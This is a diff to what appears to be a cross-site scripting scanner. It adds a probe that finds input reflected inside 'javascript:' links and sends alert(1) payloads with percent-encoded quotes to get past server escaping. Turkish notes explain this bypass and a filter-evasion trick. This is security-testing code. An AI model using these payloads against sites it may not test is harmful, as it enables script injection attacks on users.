@@ -1375,13 +1375,98 @@ def _scheme_mode(send, mk, pr):
     return None
 
 
+JSURI_ATTR_RE = re.compile(
+    r"""\b(?:href|src|action|formaction|data)\s*=\s*(?:"([^"]*)"|'([^']*)')""", re.I)
+JSURI_MAX = 6
+
+
+def _jsuri_values(body):
+    out = []
+    for m in JSURI_ATTR_RE.finditer(body or ""):
+        raw = m.group(1) if m.group(1) is not None else m.group(2)
+        val = html_mod.unescape(raw or "").strip()
+        if val.lower().startswith("javascript:"):
+            out.append(val[len("javascript:"):])
+    return out
+
+
+def _js_quote_state(code):
+    q = None
+    esc = False
+    for ch in code:
+        if esc:
+            esc = False
+            continue
+        if ch == "\\":
+            esc = True
+            continue
+        if q is None:
+            if ch in "'\"`":
+                q = ch
+        elif ch == q:
+            q = None
+    return q, esc
+
+
+def _jsuri_mode(send, mk, pr):
+    if pr is None or pr.get("mode") != "normal":
+        return None
+    quotes = []
+    for code in _jsuri_values(pr.get("body") or ""):
+        dec = unquote(code)
+        i = dec.find(mk)
+        if i < 0:
+            continue
+        q = _js_quote_state(dec[:i])[0]
+        if q not in quotes:
+            quotes.append(q)
+    if not quotes:
+        return None
+    cands = []
+    for q in quotes:
+        if q is None:
+            cands += ["alert(1)", "1);alert(1)//", "1;alert(1)//"]
+        else:
+            e = "%%%02X" % ord(q)
+            cands += [e + "-alert(1)-" + e, e + ");alert(1)//", e + ";alert(1)//",
+                      e + "-alert%281%29-" + e]
+    for v in cands[:JSURI_MAX]:
+        r = send(v)
+        if r is None or _is_block(r):
+            continue
+        try:
+            txt = r.text or ""
+        except Exception:
+            continue
+        want = unquote(v)
+        for code in _jsuri_values(txt):
+            if v not in code:
+                continue
+            dec = unquote(code)
+            j = dec.find(want)
+            if j < 0:
+                continue
+            q, esc = _js_quote_state(dec[:j])
+            if esc:
+                continue
+            if want[0] in "'\"`":
+                if q != want[0]:
+                    continue
+            elif q is not None:
+                continue
+            return {"working": [v], "status": r.status_code, "body": txt, "ctx": "uri",
+                    "jsuri": True}
+    return None
+
+
 def _late_modes(send, mk, pr):
     if pr is None:
         return None
     ct = (pr.get("ctfull") or pr.get("ctype") or "").lower()
     if ct and not any(x in ct for x in ("html", "xml", "svg")):
         return None
-    return _scheme_mode(send, mk, pr) or _dropchar_mode(send, mk, pr)
+    return _scheme_mode(send, mk, pr) or _jsuri_mode(send, mk, pr) \
+        or _dropchar_mode(send, mk, pr)
 
 
 SANITIZER_PROBE = '<b>%s</b><a href="/%s">%s</a>'
@@ -1528,6 +1613,12 @@ def _tag_finding(url, param, mk, tm, method="GET"):
         f["note"] = ("suzgec denetimden SONRA %r karakterini siliyor; anahtar sozcuklerin "
                      "icine bu karakter konunca denetim tanimiyor, silinince yuk calisir "
                      "halde kaliyor" % tm["dropchar"])
+    if tm.get("jsuri"):
+        f["probe"] = "jsuri"
+        f["how"] = "js-uri-decode"
+        f["note"] = ("deger bir javascript: adresinin icine yaziliyor; tarayici bu adresi "
+                     "calistirmadan once yuzde kodlarini cozdugu icin yuzde kodlu tirnak "
+                     "sunucunun kacisini atlatir; baglantiya tiklama gerekir")
     if tm.get("sanitizer"):
         f["probe"] = "sanitizer"
         f["note"] = ("temizleyici bazi etiketlere izin veriyor; tehlikeli oznitelik "
